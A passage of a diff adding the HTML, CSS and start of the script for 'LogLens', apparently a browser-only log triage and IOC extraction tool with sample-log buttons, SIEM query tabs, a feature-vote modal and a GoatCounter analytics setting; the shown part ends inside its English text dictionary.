@@ -1,0 +1,2191 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>LogLens — Instant Client-Side SOC Log Triage & IOC Analyzer</title>
+  <meta name="description" content="Free, 100% client-side log triage and IOC extractor for SOC analysts, sysadmins, and security learners. Drop SSH, Nginx/Apache, CSV, or raw logs — zero uploads." />
+  <style>
+    :root {
+      --bg: #080c14;
+      --bg-elev: #0f1623;
+      --card: #121b2b;
+      --card-2: #162135;
+      --border: #22304a;
+      --border-soft: #1b273d;
+      --text: #e6edf7;
+      --muted: #8fa3bf;
+      --dim: #647896;
+      --accent: #38bdf8;
+      --accent-soft: rgba(56, 189, 248, 0.14);
+      --green: #10b981;
+      --green-soft: rgba(16, 185, 129, 0.14);
+      --amber: #f59e0b;
+      --amber-soft: rgba(245, 158, 11, 0.14);
+      --orange: #f97316;
+      --orange-soft: rgba(249, 115, 22, 0.14);
+      --red: #ef4444;
+      --red-soft: rgba(239, 68, 68, 0.16);
+      --purple: #a78bfa;
+      --purple-soft: rgba(167, 139, 250, 0.14);
+      --radius: 12px;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", "Courier New", monospace;
+      --sans: Inter, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    * { box-sizing: border-box; }
+    html, body {
+      margin: 0; padding: 0;
+      background: radial-gradient(circle at top right, #101e36 0%, var(--bg) 42%);
+      color: var(--text);
+      font-family: var(--sans);
+      min-height: 100vh;
+      line-height: 1.45;
+    }
+    a { color: var(--accent); text-decoration: none; }
+    a:hover { text-decoration: underline; }
+
+    .container {
+      max-width: 1280px;
+      margin: 0 auto;
+      padding: 20px 18px 60px;
+    }
+
+    /* Header */
+    .topbar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 14px;
+      padding-bottom: 18px;
+      border-bottom: 1px solid var(--border-soft);
+      margin-bottom: 22px;
+    }
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+    .logo {
+      width: 40px; height: 40px;
+      border-radius: 10px;
+      background: linear-gradient(135deg, #0ea5e9, #10b981);
+      display: grid; place-items: center;
+      color: #05101c;
+      font-weight: 800;
+      font-size: 18px;
+      box-shadow: 0 6px 22px rgba(14, 165, 233, 0.25);
+    }
+    .brand h1 {
+      margin: 0;
+      font-size: 20px;
+      letter-spacing: -0.02em;
+      display: flex; align-items: center; gap: 8px;
+    }
+    .beta-pill {
+      font-size: 10px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--green);
+      background: var(--green-soft);
+      border: 1px solid rgba(16, 185, 129, 0.35);
+      padding: 2px 7px;
+      border-radius: 999px;
+    }
+    .brand p {
+      margin: 2px 0 0;
+      font-size: 12.5px;
+      color: var(--muted);
+    }
+    .top-actions {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 8px;
+    }
+    .privacy-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+      color: var(--green);
+      background: var(--green-soft);
+      border: 1px solid rgba(16, 185, 129, 0.28);
+      padding: 6px 10px;
+      border-radius: 999px;
+      font-weight: 500;
+    }
+    .dot {
+      width: 7px; height: 7px; border-radius: 50%;
+      background: var(--green);
+      box-shadow: 0 0 8px var(--green);
+    }
+
+    /* Buttons & Controls */
+    button, .btn {
+      font-family: inherit;
+      font-size: 13px;
+      font-weight: 600;
+      border-radius: 9px;
+      border: 1px solid var(--border);
+      background: var(--card-2);
+      color: var(--text);
+      padding: 8px 13px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: all 0.14s ease;
+    }
+    button:hover, .btn:hover {
+      border-color: var(--accent);
+      background: #1a2942;
+      text-decoration: none;
+    }
+    button.primary {
+      background: linear-gradient(135deg, #0ea5e9, #0284c7);
+      border-color: #38bdf8;
+      color: #fff;
+      box-shadow: 0 4px 14px rgba(14, 165, 233, 0.25);
+    }
+    button.primary:hover {
+      background: linear-gradient(135deg, #38bdf8, #0ea5e9);
+    }
+    button.accent-green {
+      background: var(--green-soft);
+      border-color: rgba(16, 185, 129, 0.45);
+      color: #6ee7b7;
+    }
+    button.small { padding: 5px 10px; font-size: 12px; border-radius: 7px; }
+    button.ghost { background: transparent; border-color: var(--border-soft); color: var(--muted); }
+    button.ghost:hover { color: var(--text); border-color: var(--border); }
+    button.active {
+      background: var(--accent-soft);
+      border-color: var(--accent);
+      color: var(--accent);
+    }
+    button:disabled { opacity: 0.45; cursor: not-allowed; }
+
+    /* Cards & Grid */
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 16px;
+      box-shadow: 0 8px 28px rgba(0, 0, 0, 0.22);
+    }
+    .card-head {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-bottom: 12px;
+    }
+    .card-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--text);
+      margin: 0;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .card-sub {
+      font-size: 12px;
+      color: var(--muted);
+    }
+
+    /* Input section */
+    .input-grid {
+      display: grid;
+      grid-template-columns: 1.25fr 1fr;
+      gap: 16px;
+      margin-bottom: 18px;
+    }
+    @media (max-width: 900px) {
+      .input-grid { grid-template-columns: 1fr; }
+    }
+    .dropzone {
+      border: 1.5px dashed #2e4568;
+      border-radius: 10px;
+      padding: 20px;
+      text-align: center;
+      background: rgba(10, 17, 29, 0.6);
+      transition: all 0.15s ease;
+      cursor: pointer;
+    }
+    .dropzone.drag {
+      border-color: var(--accent);
+      background: var(--accent-soft);
+    }
+    .dropzone strong { color: var(--accent); }
+    .dropzone p { margin: 6px 0 0; font-size: 12px; color: var(--muted); }
+    .sample-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-top: 12px;
+      align-items: center;
+    }
+    textarea#logInput {
+      width: 100%;
+      min-height: 158px;
+      resize: vertical;
+      background: #090e18;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      color: #cfe0f5;
+      font-family: var(--mono);
+      font-size: 12px;
+      padding: 12px;
+      outline: none;
+    }
+    textarea#logInput:focus { border-color: var(--accent); }
+    .analyze-bar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-top: 12px;
+    }
+    .meta-hint { font-size: 12px; color: var(--muted); }
+
+    /* KPI Strip */
+    .hidden { display: none !important; }
+    .kpi-grid {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 12px;
+      margin-bottom: 16px;
+    }
+    @media (max-width: 1000px) { .kpi-grid { grid-template-columns: repeat(3, 1fr); } }
+    @media (max-width: 600px) { .kpi-grid { grid-template-columns: repeat(2, 1fr); } }
+    .kpi {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 14px 15px;
+    }
+    .kpi-label { font-size: 11.5px; color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
+    .kpi-val { font-size: 26px; font-weight: 800; margin-top: 4px; letter-spacing: -0.02em; }
+    .kpi-foot { font-size: 11.5px; color: var(--dim); margin-top: 3px; }
+    .sev-critical { color: #fca5a5; }
+    .sev-high { color: #fdba74; }
+    .sev-medium { color: #fcd34d; }
+    .sev-low { color: #7dd3fc; }
+    .sev-clean { color: #6ee7b7; }
+
+    /* Badges */
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      font-size: 11px;
+      font-weight: 700;
+      padding: 2px 7px;
+      border-radius: 999px;
+      text-transform: uppercase;
+      letter-spacing: 0.03em;
+      white-space: nowrap;
+    }
+    .b-critical { background: var(--red-soft); color: #fca5a5; border: 1px solid rgba(239,68,68,0.4); }
+    .b-high { background: var(--orange-soft); color: #fdba74; border: 1px solid rgba(249,115,22,0.4); }
+    .b-medium { background: var(--amber-soft); color: #fcd34d; border: 1px solid rgba(245,158,11,0.4); }
+    .b-low { background: var(--accent-soft); color: #7dd3fc; border: 1px solid rgba(56,189,248,0.35); }
+    .b-info { background: rgba(143,163,191,0.12); color: #cbd5e1; border: 1px solid rgba(143,163,191,0.25); }
+    .b-priv { background: var(--purple-soft); color: #ddd6fe; border: 1px solid rgba(167,139,250,0.35); }
+    .b-pub { background: var(--green-soft); color: #6ee7b7; border: 1px solid rgba(16,185,129,0.3); }
+
+    /* Two-column dashboards */
+    .dash-grid {
+      display: grid;
+      grid-template-columns: 1.25fr 1fr;
+      gap: 16px;
+      margin-bottom: 16px;
+    }
+    @media (max-width: 960px) { .dash-grid { grid-template-columns: 1fr; } }
+
+    .export-strip {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-bottom: 16px;
+      padding: 12px 16px;
+      background: linear-gradient(90deg, rgba(16,185,129,0.08), rgba(56,189,248,0.08));
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+    }
+    .export-btns { display: flex; flex-wrap: wrap; gap: 8px; }
+
+    /* Charts */
+    .chart-wrap {
+      width: 100%;
+      overflow-x: auto;
+    }
+    .bar-row {
+      display: grid;
+      grid-template-columns: 138px 1fr 78px;
+      gap: 10px;
+      align-items: center;
+      padding: 6px 4px;
+      border-radius: 7px;
+      cursor: pointer;
+      transition: background 0.12s;
+    }
+    .bar-row:hover { background: rgba(56,189,248,0.08); }
+    .bar-label {
+      font-family: var(--mono);
+      font-size: 12px;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+    .bar-track {
+      height: 10px;
+      background: #0a101b;
+      border-radius: 999px;
+      overflow: hidden;
+      border: 1px solid var(--border-soft);
+    }
+    .bar-fill {
+      height: 100%;
+      border-radius: 999px;
+      background: linear-gradient(90deg, #0ea5e9, #38bdf8);
+    }
+    .bar-fill.danger { background: linear-gradient(90deg, #f97316, #ef4444); }
+    .bar-fill.warn { background: linear-gradient(90deg, #f59e0b, #fbbf24); }
+    .bar-fill.med { background: linear-gradient(90deg, #eab308, #facc15); }
+    .bar-val {
+      font-family: var(--mono);
+      font-size: 11.5px;
+      text-align: right;
+      color: var(--muted);
+    }
+
+    /* Tabs */
+    .tabs {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      border-bottom: 1px solid var(--border-soft);
+      padding-bottom: 10px;
+      margin-bottom: 14px;
+    }
+    .tab-panel { display: none; }
+    .tab-panel.active { display: block; }
+
+    /* Filters & Table */
+    .filter-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      align-items: center;
+      margin-bottom: 12px;
+    }
+    input[type="text"], select {
+      background: #090e18;
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      color: var(--text);
+      padding: 7px 10px;
+      font-size: 12.5px;
+      font-family: inherit;
+      outline: none;
+    }
+    input[type="text"]:focus, select:focus { border-color: var(--accent); }
+    .table-wrap {
+      width: 100%;
+      overflow-x: auto;
+      border: 1px solid var(--border-soft);
+      border-radius: 10px;
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 12.5px;
+    }
+    th {
+      background: #0d1524;
+      color: var(--muted);
+      font-weight: 700;
+      text-align: left;
+      padding: 9px 10px;
+      border-bottom: 1px solid var(--border);
+      white-space: nowrap;
+      font-size: 11.5px;
+      text-transform: uppercase;
+      letter-spacing: 0.03em;
+    }
+    td {
+      padding: 8px 10px;
+      border-bottom: 1px solid var(--border-soft);
+      vertical-align: top;
+    }
+    tr:hover td { background: rgba(255,255,255,0.02); }
+    .log-snippet {
+      font-family: var(--mono);
+      font-size: 11.5px;
+      color: #c8d8ec;
+      word-break: break-all;
+      max-width: 520px;
+    }
+    .pagination {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-top: 10px;
+      font-size: 12px;
+      color: var(--muted);
+    }
+
+    /* IOC Grid */
+    .ioc-grid {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 12px;
+    }
+    @media (max-width: 820px) { .ioc-grid { grid-template-columns: 1fr; } }
+    .ioc-box {
+      background: #0b111d;
+      border: 1px solid var(--border-soft);
+      border-radius: 10px;
+      padding: 12px;
+    }
+    .ioc-head {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 8px;
+      gap: 6px;
+    }
+    .ioc-list {
+      max-height: 220px;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 5px;
+    }
+    .ioc-item {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 8px;
+      font-family: var(--mono);
+      font-size: 12px;
+      background: #10192b;
+      padding: 5px 8px;
+      border-radius: 6px;
+      border: 1px solid transparent;
+    }
+    .ioc-item:hover { border-color: var(--border); }
+    .ioc-text { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+    .ioc-links { display: flex; gap: 5px; flex-shrink: 0; font-family: var(--sans); font-size: 10.5px; }
+    .ioc-links a {
+      background: #1a2842;
+      padding: 2px 5px;
+      border-radius: 4px;
+      color: #93c5fd;
+    }
+
+    /* Code blocks for SIEM Queries */
+    pre.codebox {
+      background: #080d16;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 12px 14px;
+      font-family: var(--mono);
+      font-size: 12px;
+      color: #a5f3fc;
+      overflow-x: auto;
+      margin: 0 0 10px;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    /* Alerts / Summary findings */
+    .finding-list { display: flex; flex-direction: column; gap: 8px; }
+    .finding-item {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 12px;
+      background: #0b121f;
+      border: 1px solid var(--border-soft);
+      border-left: 3px solid var(--accent);
+      border-radius: 8px;
+      padding: 10px 12px;
+    }
+    .finding-item.f-critical { border-left-color: var(--red); }
+    .finding-item.f-high { border-left-color: var(--orange); }
+    .finding-item.f-medium { border-left-color: var(--amber); }
+    .finding-item.f-low { border-left-color: var(--accent); }
+    .finding-title { font-weight: 700; font-size: 13px; margin-bottom: 2px; }
+    .finding-desc { font-size: 12px; color: var(--muted); }
+
+    /* Modal */
+    .modal-backdrop {
+      position: fixed; inset: 0;
+      background: rgba(4, 7, 13, 0.78);
+      display: grid; place-items: center;
+      padding: 16px;
+      z-index: 1000;
+    }
+    .modal {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      max-width: 520px;
+      width: 100%;
+      padding: 20px;
+      box-shadow: 0 24px 70px rgba(0, 0, 0, 0.55);
+    }
+    .modal h3 { margin: 0 0 8px; font-size: 17px; }
+    .modal p { margin: 0 0 12px; font-size: 13px; color: var(--muted); }
+    .check-grid { display: grid; gap: 8px; margin-bottom: 14px; }
+    .check-opt {
+      display: flex; align-items: center; gap: 10px;
+      background: #0c1423;
+      border: 1px solid var(--border-soft);
+      padding: 9px 11px;
+      border-radius: 8px;
+      font-size: 13px;
+      cursor: pointer;
+    }
+    .check-opt input { accent-color: var(--accent); }
+
+    /* Toast */
+    .toast {
+      position: fixed;
+      bottom: 20px; right: 20px;
+      background: #0f1f33;
+      border: 1px solid var(--accent);
+      color: var(--text);
+      padding: 10px 14px;
+      border-radius: 10px;
+      font-size: 13px;
+      font-weight: 600;
+      box-shadow: 0 12px 30px rgba(0,0,0,0.45);
+      z-index: 1200;
+    }
+
+    /* Footer */
+    footer {
+      margin-top: 28px;
+      padding-top: 16px;
+      border-top: 1px solid var(--border-soft);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      font-size: 12px;
+      color: var(--dim);
+    }
+    .warn-box {
+      background: rgba(245, 158, 11, 0.1);
+      border: 1px solid rgba(245, 158, 11, 0.35);
+      color: #fde68a;
+      padding: 9px 12px;
+      border-radius: 9px;
+      font-size: 12.5px;
+      margin-bottom: 14px;
+    }
+    .risk-meter {
+      height: 8px;
+      background: #090e18;
+      border-radius: 999px;
+      overflow: hidden;
+      margin-top: 8px;
+      border: 1px solid var(--border-soft);
+    }
+    .risk-fill { height: 100%; border-radius: 999px; transition: width 0.3s ease; }
+    .active-filter-chip {
+      display: inline-flex; align-items: center; gap: 6px;
+      background: var(--accent-soft);
+      border: 1px solid var(--accent);
+      color: #bae6fd;
+      padding: 3px 9px;
+      border-radius: 999px;
+      font-size: 12px;
+    }
+
+    @media print {
+      body { background: #fff !important; color: #111 !important; }
+      .topbar, .input-grid, .export-strip, .filter-bar, .pagination, footer, .modal-backdrop, .toast, #proBanner { display: none !important; }
+      .card, .kpi { background: #fff !important; border: 1px solid #cbd5e1 !important; color: #111 !important; box-shadow: none !important; }
+      .log-snippet, pre.codebox { background: #f8fafc !important; color: #0f172a !important; border: 1px solid #cbd5e1 !important; }
+      .tab-panel { display: block !important; margin-bottom: 20px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <!-- Top Bar -->
+    <header class="topbar">
+      <div class="brand">
+        <div class="logo">LL</div>
+        <div>
+          <h1>
+            LogLens
+            <span class="beta-pill" data-i18n="betaPill">Free Beta</span>
+          </h1>
+          <p data-i18n="tagline">Instant client-side log triage, IOC extractor &amp; SIEM query builder.</p>
+        </div>
+      </div>
+      <div class="top-actions">
+        <span class="privacy-badge" title="Log parsing runs purely in JavaScript inside your browser.">
+          <span class="dot"></span>
+          <span data-i18n="privacyBadge">100% Local • 0 Bytes Uploaded</span>
+        </span>
+        <button class="small ghost" id="langToggle" type="button">TR / EN</button>
+        <button class="small accent-green" id="proBtn" type="button" data-i18n="feedbackBtn">Feedback / Vote Pro</button>
+      </div>
+    </header>
+
+    <!-- Input Panel -->
+    <section class="input-grid">
+      <div class="card">
+        <div class="card-head">
+          <h2 class="card-title" data-i18n="uploadTitle">1. Drop Log File or Load Sample</h2>
+          <span class="card-sub" data-i18n="uploadSub">.log, .txt, .csv, .json (processed locally)</span>
+        </div>
+        <div class="dropzone" id="dropzone" tabindex="0" role="button" aria-label="Upload log file">
+          <div style="font-size:26px; margin-bottom:4px;">&#128194;</div>
+          <div data-i18n="dropText">Drag &amp; drop a log file here, or <strong>click to browse</strong></div>
+          <p data-i18n="dropHint">Supports Linux SSH auth.log, Nginx/Apache access.log, Firewall CSV, NDJSON, or raw text logs.</p>
+          <input type="file" id="fileInput" accept=".log,.txt,.csv,.json,.ndjson,.syslog,.out" class="hidden" />
+        </div>
+        <div class="sample-row">
+          <span class="card-sub" data-i18n="trySample">Try a sample:</span>
+          <button class="small" type="button" data-sample="ssh" data-i18n="sampleSsh">SSH Brute Force</button>
+          <button class="small" type="button" data-sample="web" data-i18n="sampleWeb">Web Attacks (SQLi/XSS)</button>
+          <button class="small" type="button" data-sample="fw" data-i18n="sampleFw">Firewall / Endpoint CSV</button>
+        </div>
+      </div>
+
+      <div class="card" style="display:flex; flex-direction:column;">
+        <div class="card-head">
+          <h2 class="card-title" data-i18n="pasteTitle">2. Or Paste Raw Logs</h2>
+          <button class="small ghost" id="clearBtn" type="button" data-i18n="clearBtn">Clear</button>
+        </div>
+        <textarea id="logInput" placeholder="Paste SSH auth.log, Apache/Nginx access logs, CSV exports, or raw incident logs here..."></textarea>
+        <div class="analyze-bar">
+          <span class="meta-hint" id="inputStats">0 lines • Ready</span>
+          <button class="primary" id="analyzeBtn" type="button" data-i18n="analyzeBtn">Analyze Logs &#9654;</button>
+        </div>
+      </div>
+    </section>
+
+    <div id="warnBox" class="warn-box hidden"></div>
+
+    <!-- Results Section -->
+    <main id="resultsSection" class="hidden">
+      <!-- Export & Format Strip -->
+      <div class="export-strip">
+        <div style="display:flex; flex-wrap:wrap; align-items:center; gap:10px;">
+          <span class="badge b-info" id="detectedFormat">FORMAT: RAW</span>
+          <span class="card-sub" id="analysisMeta"></span>
+        </div>
+        <div class="export-btns">
+          <button class="small" id="toggleDefangBtn" type="button" data-i18n="defangBtn">Defang IOCs: ON</button>
+          <button class="small" id="exportCsvBtn" type="button" data-i18n="exportCsv">Export CSV</button>
+          <button class="small" id="exportJsonBtn" type="button" data-i18n="exportJson">Export JSON</button>
+          <button class="small primary" id="exportReportBtn" type="button" data-i18n="exportReport">Triage Report (HTML)</button>
+        </div>
+      </div>
+
+      <!-- KPI Strip -->
+      <section class="kpi-grid">
+        <div class="kpi">
+          <div class="kpi-label" data-i18n="kpiLines">Lines Analyzed</div>
+          <div class="kpi-val" id="kpiLines">0</div>
+          <div class="kpi-foot" id="kpiRange">—</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-label" data-i18n="kpiRisk">Risk Score</div>
+          <div class="kpi-val" id="kpiRisk">0/100</div>
+          <div class="risk-meter"><div class="risk-fill" id="riskFill" style="width:0%"></div></div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-label" data-i18n="kpiFlagged">Flagged Events</div>
+          <div class="kpi-val sev-high" id="kpiFlagged">0</div>
+          <div class="kpi-foot" id="kpiSevBreakdown">0 Crit • 0 High</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-label" data-i18n="kpiIps">Unique IPs</div>
+          <div class="kpi-val" id="kpiIps">0</div>
+          <div class="kpi-foot" id="kpiIpSplit">0 Public • 0 Private</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-label" data-i18n="kpiIocs">Total IOCs</div>
+          <div class="kpi-val sev-low" id="kpiIocs">0</div>
+          <div class="kpi-foot" id="kpiIocFoot">IPs, URLs, Domains, Hashes</div>
+        </div>
+      </section>
+
+      <!-- Charts & Top Summary -->
+      <section class="dash-grid">
+        <div class="card">
+          <div class="card-head">
+            <h3 class="card-title" data-i18n="timelineTitle">Activity &amp; Suspicious Spike Timeline</h3>
+            <span class="card-sub" id="timelineSub"></span>
+          </div>
+          <div class="chart-wrap" id="timelineChart"></div>
+        </div>
+        <div class="card">
+          <div class="card-head">
+            <h3 class="card-title" data-i18n="topIpsTitle">Top Source / Active IPs</h3>
+            <span class="card-sub" data-i18n="clickFilterHint">Click an IP to filter events</span>
+          </div>
+          <div id="topIpsChart"></div>
+        </div>
+      </section>
+
+      <!-- Tabs -->
+      <section class="card">
+        <div class="tabs" role="tablist">
+          <button class="small active" data-tab="findings" type="button" data-i18n="tabFindings">Findings Summary</button>
+          <button class="small" data-tab="events" type="button" data-i18n="tabEvents">Flagged Events</button>
+          <button class="small" data-tab="iocs" type="button" data-i18n="tabIocs">Extracted IOCs</button>
+          <button class="small" data-tab="queries" type="button" data-i18n="tabQueries">SIEM Hunt Queries (SPL / KQL)</button>
+        </div>
+
+        <!-- Findings Tab -->
+        <div class="tab-panel active" id="panel-findings">
+          <div class="finding-list" id="findingsList"></div>
+          <div id="httpStatusWrap" class="hidden" style="margin-top:16px;">
+            <h4 class="card-title" style="margin-bottom:8px;" data-i18n="httpDistTitle">HTTP Status Code Breakdown</h4>
+            <div id="httpStatusChart"></div>
+          </div>
+        </div>
+
+        <!-- Events Tab -->
+        <div class="tab-panel" id="panel-events">
+          <div class="filter-bar">
+            <select id="sevFilter" aria-label="Filter severity">
+              <option value="ALL">All Severities</option>
+              <option value="CRITICAL">CRITICAL</option>
+              <option value="HIGH">HIGH</option>
+              <option value="MEDIUM">MEDIUM</option>
+              <option value="LOW">LOW</option>
+            </select>
+            <select id="catFilter" aria-label="Filter category">
+              <option value="ALL">All Categories</option>
+            </select>
+            <input type="text" id="searchFilter" placeholder="Search IP, payload, line..." style="flex:1; min-width:180px;" />
+            <span id="ipFilterChip" class="active-filter-chip hidden"></span>
+          </div>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th style="width:62px;">Line</th>
+                  <th style="width:86px;" data-i18n="colSev">Severity</th>
+                  <th style="width:165px;" data-i18n="colRule">Detection Rule</th>
+                  <th style="width:128px;">IP</th>
+                  <th data-i18n="colSnippet">Log Snippet</th>
+                </tr>
+              </thead>
+              <tbody id="eventsBody"></tbody>
+            </table>
+          </div>
+          <div class="pagination">
+            <span id="pageInfo">Showing 0</span>
+            <div style="display:flex; gap:6px;">
+              <button class="small" id="prevPageBtn" type="button">&larr; Prev</button>
+              <button class="small" id="nextPageBtn" type="button">Next &rarr;</button>
+            </div>
+          </div>
+        </div>
+
+        <!-- IOCs Tab -->
+        <div class="tab-panel" id="panel-iocs">
+          <div style="display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:8px; margin-bottom:12px;">
+            <span class="card-sub" data-i18n="iocNote">Passive OSINT links open only if you click them. No automated lookups are made.</span>
+            <button class="small" id="copyAllIocsBtn" type="button" data-i18n="copyAllIocs">Copy All IOCs</button>
+          </div>
+          <div class="ioc-grid" id="iocGrid"></div>
+        </div>
+
+        <!-- SIEM Queries Tab -->
+        <div class="tab-panel" id="panel-queries">
+          <p class="card-sub" style="margin-top:0;" data-i18n="siemNote">Auto-populated using the top suspicious public IPs and indicators detected in this log.</p>
+          <div id="queriesContainer"></div>
+        </div>
+      </section>
+
+      <!-- Subtle Pro Interest Banner -->
+      <section id="proBanner" class="card" style="margin-top:16px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; border-color:rgba(56,189,248,0.35);">
+        <div>
+          <div style="font-weight:700; font-size:14px;" data-i18n="proBannerTitle">LogLens is free during beta — tell us what you'd actually use next.</div>
+          <div class="card-sub" data-i18n="proBannerSub">Vote for upcoming Pro modules (50MB+ log streaming, custom Sigma rules, branded PDF reports, AI incident summaries).</div>
+        </div>
+        <button class="small primary" id="proBannerBtn" type="button" data-i18n="voteFeaturesBtn">Vote Features &rarr;</button>
+      </section>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+      <div>
+        <strong style="color:var(--text);">LogLens Lite v1.4</strong> —
+        <span data-i18n="footerPrivacy">Logs are parsed 100% locally in your browser.</span>
+        <span id="localUsageStat" style="margin-left:8px; color:var(--muted);"></span>
+      </div>
+      <div style="display:flex; gap:12px; align-items:center;">
+        <a href="#" id="githubLink" class="hidden" target="_blank" rel="noopener noreferrer">GitHub</a>
+        <span id="analyticsStatus" data-i18n="analyticsOff">Telemetry: Off (standalone mode)</span>
+      </div>
+    </footer>
+  </div>
+
+  <!-- Feedback / Pro Roadmap Modal -->
+  <div class="modal-backdrop hidden" id="feedbackModal" role="dialog" aria-modal="true">
+    <div class="modal">
+      <div style="display:flex; justify-content:space-between; align-items:center;">
+        <h3 data-i18n="modalTitle">Help Shape LogLens Pro</h3>
+        <button class="small ghost" id="closeModalBtn" type="button">&times;</button>
+      </div>
+      <p data-i18n="modalDesc">Everything you see today is completely free. Which feature would save you the most time next?</p>
+      <div class="check-grid">
+        <label class="check-opt"><input type="checkbox" value="streaming_50mb" /> <span data-i18n="optStream">50MB+ / GB streaming parser (zero browser freeze)</span></label>
+        <label class="check-opt"><input type="checkbox" value="sigma_yara" /> <span data-i18n="optSigma">Custom Sigma / YARA-style rule uploader</span></label>
+        <label class="check-opt"><input type="checkbox" value="branded_pdf" /> <span data-i18n="optPdf">Branded Executive PDF Incident Reports</span></label>
+        <label class="check-opt"><input type="checkbox" value="evtx_pcap" /> <span data-i18n="optEvtx">Native .evtx &amp; .pcap triage inside browser</span></label>
+        <label class="check-opt"><input type="checkbox" value="enrichment" /> <span data-i18n="optEnrich">Optional BYO-key AbuseIPDB / VirusTotal batch check</span></label>
+      </div>
+      <div style="display:flex; gap:8px; justify-content:flex-end; flex-wrap:wrap;">
+        <button class="ghost" id="cancelModalBtn" type="button" data-i18n="closeBtn">Close</button>
+        <button class="primary" id="submitVoteBtn" type="button" data-i18n="submitVoteBtn">Submit Vote</button>
+      </div>
+      <p id="formLinkNote" class="card-sub" style="margin-top:10px; margin-bottom:0;"></p>
+    </div>
+  </div>
+
+  <div class="toast hidden" id="toast"></div>
+
+  <script>
+    /* =====================================================================
+       LOGLENS CONFIGURATION (Edit these 4 values after deploying!)
+       - goatcounterEndpoint: Free privacy analytics count URL
+         Example: "https://yourname.goatcounter.com/count"
+       - cloudflareBeaconToken: Optional Cloudflare Web Analytics token
+       - feedbackFormUrl: Optional Tally / Google Form URL for Pro waitlist
+       - githubUrl: Optional GitHub repository URL
+       ===================================================================== */
+    // Connected to GoatCounter dashboard: https://loglens-mushu.goatcounter.com
+    const LOGLENS_CONFIG = {
+      goatcounterEndpoint: "https://loglens-mushu.goatcounter.com/count",
+      cloudflareBeaconToken: "",
+      feedbackFormUrl: "",
+      githubUrl: ""
+    };
+
+    /* ================= i18n Dictionary ================= */
+    const I18N = {
+      en: {
+        betaPill: "Free Beta",
+        tagline: "Instant client-side log triage, IOC extractor & SIEM query builder.",
+        privacyBadge: "100% Local • 0 Bytes Uploaded",
+        feedbackBtn: "Feedback / Vote Pro",
+        uploadTitle: "1. Drop Log File or Load Sample",
+        uploadSub: ".log, .txt, .csv, .json (processed locally)",
+        dropText: "Drag & drop a log file here, or <strong>click to browse</strong>",
+        dropHint: "Supports Linux SSH auth.log, Nginx/Apache access.log, Firewall CSV, NDJSON, or raw text logs.",
+        trySample: "Try a sample:",
+        sampleSsh: "SSH Brute Force",
+        sampleWeb: "Web Attacks (SQLi/XSS)",
+        sampleFw: "Firewall / Endpoint CSV",
+        pasteTitle: "2. Or Paste Raw Logs",
+        clearBtn: "Clear",
+        analyzeBtn: "Analyze Logs ▶",
+        defangBtn: "Defang IOCs: ON",
+        defangOff: "Defang IOCs: OFF",
+        exportCsv: "Export CSV",
+        exportJson: "Export JSON",
+        exportReport: "Triage Report (HTML)",
+        kpiLines: "Lines Analyzed",
+        kpiRisk: "Risk Score",
+        kpiFlagged: "Flagged Events",
+        kpiIps: "Unique IPs",
+        kpiIocs: "Total IOCs",
+        timelineTitle: "Activity & Suspicious Spike Timeline",
